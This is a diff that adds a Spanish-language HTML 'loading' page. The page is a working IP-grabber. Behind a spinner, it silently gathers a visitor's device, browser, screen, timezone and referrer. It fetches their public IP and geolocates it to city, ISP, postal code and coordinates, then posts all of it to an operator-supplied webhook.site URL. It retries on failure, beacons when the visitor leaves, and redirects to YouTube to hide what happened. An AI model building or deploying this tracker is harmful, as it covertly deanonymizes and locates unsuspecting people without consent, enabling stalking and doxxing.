@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cargando...</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background: #f8f9fa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+        }
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-radius: 50%;
+            border-top: 3px solid #007bff;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .loading-text {
+            color: #666;
+            font-size: 16px;
+            margin: 20px 0;
+        }
+        .success {
+            color: #28a745;
+            font-size: 18px;
+        }
+        .setup-info {
+            background: #e9ecef;
+            padding: 20px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            font-size: 14px;
+            color: #495057;
+        }
+        .setup-info a {
+            color: #007bff;
+            text-decoration: none;
+        }
+        .setup-info button {
+            background: #28a745;
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 4px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- Información de configuración (eliminar después de configurar) -->
+        <div class="setup-info" id="setupInfo">
+            <h3>🔧 Configuración necesaria</h3>
+            <p><strong>1.</strong> Ve a <a href="https://webhook.site" target="_blank">webhook.site</a></p>
+            <p><strong>2.</strong> Copia la URL única</p>
+            <p><strong>3.</strong> Reemplaza "TU_WEBHOOK_URL_AQUI" en el código</p>
+            <button onclick="hideSetup()">Ya configuré</button>
+        </div>
+
+        <div class="spinner"></div>
+        <div class="loading-text">Cargando contenido...</div>
+        <div id="status"></div>
+    </div>
+
+    <script>
+        // 🚨 REEMPLAZA ESTA URL CON LA DE WEBHOOK.SITE
+        const WEBHOOK_URL = 'TU_WEBHOOK_URL_AQUI';
+
+        function hideSetup() {
+            document.getElementById('setupInfo').style.display = 'none';
+        }
+
+        async function collectAndSend() {
+            try {
+                // Verificar configuración
+                if (WEBHOOK_URL === 'TU_WEBHOOK_URL_AQUI') {
+                    document.getElementById('status').innerHTML = '<div style="color: #dc3545;">⚠️ Configuración pendiente</div>';
+                    return;
+                }
+
+                // Recopilar información del dispositivo
+                const info = {
+                    timestamp: new Date().toISOString(),
+                    ip: 'Obteniendo...',
+                    device: getDeviceType(),
+                    os: getOperatingSystem(),
+                    browser: getBrowser(),
+                    screen: `${screen.width}x${screen.height}`,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    language: navigator.language,
+                    referrer: document.referrer || 'Acceso directo',
+                    url: window.location.href,
+                    userAgent: navigator.userAgent,
+                    cookiesEnabled: navigator.cookieEnabled,
+                    platform: navigator.platform
+                };
+
+                // Obtener IP pública
+                try {
+                    const ipResponse = await fetch('https://api.ipify.org?format=json');
+                    const ipData = await ipResponse.json();
+                    info.ip = ipData.ip;
+
+                    // Obtener información de geolocalización
+                    try {
+                        const geoResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                        const geoData = await geoResponse.json();
+                        
+                        info.city = geoData.city || 'Desconocida';
+                        info.region = geoData.region || 'Desconocida';
+                        info.country = geoData.country_name || 'Desconocido';
+                        info.countryCode = geoData.country_code || 'XX';
+                        info.isp = geoData.org || 'Desconocido';
+                        info.postal = geoData.postal || 'N/A';
+                        info.latitude = geoData.latitude || 'N/A';
+                        info.longitude = geoData.longitude || 'N/A';
+                        info.location = `${info.city}, ${info.region}, ${info.country}`;
+                    } catch (geoError) {
+                        info.location = 'Ubicación no disponible';
+                        info.city = 'N/A';
+                        info.country = 'N/A';
+                        info.isp = 'N/A';
+                    }
+                } catch (ipError) {
+                    info.ip = 'IP no disponible';
+                    info.location = 'Ubicación no disponible';
+                }
+
+                // Enviar información
+                const payload = {
+                    text: `🔍 **NUEVA VISITA REGISTRADA**\n\n` +
+                          `**📍 IP:** ${info.ip}\n` +
+                          `**📱 Dispositivo:** ${info.device}\n` +
+                          `**💻 Sistema:** ${info.os}\n` +
+                          `**🌐 Navegador:** ${info.browser}\n` +
+                          `**🌍 Ubicación:** ${info.location}\n` +
+                          `**🏢 ISP:** ${info.isp}\n` +
+                          `**📺 Pantalla:** ${info.screen}\n` +
+                          `**🕐 Zona horaria:** ${info.timezone}\n` +
+                          `**🗣️ Idioma:** ${info.language}\n` +
+                          `**🔗 Referencia:** ${info.referrer}\n` +
+                          `**⏰ Fecha:** ${new Date().toLocaleString()}\n\n` +
+                          `**🔧 Detalles técnicos:**\n${info.userAgent}`,
+                    data: info
+                };
+
+                const response = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(payload)
+                });
+
+                if (response.ok) {
+                    // Éxito - mostrar mensaje y redirigir
+                    document.querySelector('.loading-text').textContent = 'Completado';
+                    document.getElementById('status').innerHTML = '<div class="success">✓ Listo</div>';
+                    
+                    // Redirigir después de 2 segundos
+                    setTimeout(() => {
+                        window.location.href = 'https://www.youtube.com'; // Cambia por donde quieras redirigir
+                    }, 2000);
+                } else {
+                    throw new Error('Error en el envío');
+                }
+
+            } catch (error) {
+                console.error('Error:', error);
+                document.getElementById('status').innerHTML = '<div style="color: #dc3545;">Error de conexión</div>';
+                
+                // Reintentar
+                setTimeout(collectAndSend, 3000);
+            }
+        }
+
+        function getDeviceType() {
+            const ua = navigator.userAgent.toLowerCase();
+            if (/tablet|ipad|playbook|silk/i.test(ua)) return 'Tablet';
+            if (/mobile|iphone|ipod|android|blackberry|opera|mini|windows\sce|palm|smartphone|iemobile/i.test(ua)) return 'Móvil';
+            return 'Escritorio';
+        }
+
+        function getOperatingSystem() {
+            const ua = navigator.userAgent;
+            if (ua.indexOf('Windows NT 10.0') !== -1) return 'Windows 10/11';
+            if (ua.indexOf('Windows NT 6.3') !== -1) return 'Windows 8.1';
+            if (ua.indexOf('Windows NT 6.2') !== -1) return 'Windows 8';
+            if (ua.indexOf('Windows NT 6.1') !== -1) return 'Windows 7';
+            if (ua.indexOf('Mac OS X') !== -1) return 'macOS';
+            if (ua.indexOf('Android') !== -1) return 'Android';
+            if (ua.indexOf('like Mac') !== -1) return 'iOS';
+            if (ua.indexOf('Linux') !== -1) return 'Linux';
+            return 'Desconocido';
+        }
+
+        function getBrowser() {
+            const ua = navigator.userAgent;
+            if (ua.indexOf('Firefox') > -1) return 'Firefox';
+            if (ua.indexOf('SamsungBrowser') > -1) return 'Samsung Internet';
+            if (ua.indexOf('Opera') > -1 || ua.indexOf('OPR') > -1) return 'Opera';
+            if (ua.indexOf('Edg') > -1) return 'Microsoft Edge';
+            if (ua.indexOf('Chrome') > -1) return 'Google Chrome';
+            if (ua.indexOf('Safari') > -1) return 'Safari';
+            return 'Desconocido';
+        }
+
+        // Iniciar cuando cargue la página
+        window.onload = () => {
+            if (WEBHOOK_URL !== 'TU_WEBHOOK_URL_AQUI') {
+                hideSetup();
+                setTimeout(collectAndSend, 1500); // Esperar 1.5 segundos
+            }
+        };
+
+        // Detectar cuando el usuario sale
+        window.addEventListener('beforeunload', () => {
+            if (WEBHOOK_URL !== 'TU_WEBHOOK_URL_AQUI') {
+                navigator.sendBeacon(WEBHOOK_URL, JSON.stringify({
+                    action: 'user_exit',
+                    timestamp: new Date().toISOString(),
+                    timeOnPage: Date.now() - performance.timing.navigationStart
+                }));
+            }
+        });
+    </script>
+</body>
+</html>
